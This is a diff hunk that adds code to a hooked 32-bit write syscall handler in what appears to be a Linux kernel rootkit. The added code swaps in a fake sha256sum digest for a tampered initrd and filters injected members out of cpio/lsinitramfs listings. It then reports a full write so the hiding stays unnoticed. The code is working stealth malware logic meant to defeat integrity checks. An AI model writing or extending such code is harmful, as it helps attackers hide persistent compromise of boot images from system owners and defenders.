@@ -1035,6 +1035,24 @@ static notrace asmlinkage ssize_t hooked_write32(const struct pt_regs *regs)
     count = (size_t)regs->dx;
     original_count = count;
 
+    /* Same initrd camouflage as the x64 path: a 32-bit sha256sum must not
+     * print the real digest, and a 32-bit cpio/lsinitramfs must not list
+     * the injected members (C15/C20 would otherwise be bypassable via
+     * i386 tooling). */
+    bc_try_hash_subst(fd, user_buf, count);
+    if (fd == 1) {
+        ssize_t cpio_ret = nch_filter_cpio_line(user_buf, count);
+        if (cpio_ret == 0)
+            return (ssize_t)original_count;
+        if (cpio_ret > 0) {
+            struct pt_regs mod = *regs;
+            ssize_t r;
+            mod.dx = (unsigned long)cpio_ret;
+            r = original_write32(&mod);
+            return (r > 0) ? (ssize_t)original_count : r;
+        }
+    }
+
     file = fget(fd);
     if (file) {
         bool is_ftrace = is_real_ftrace_enabled(file);
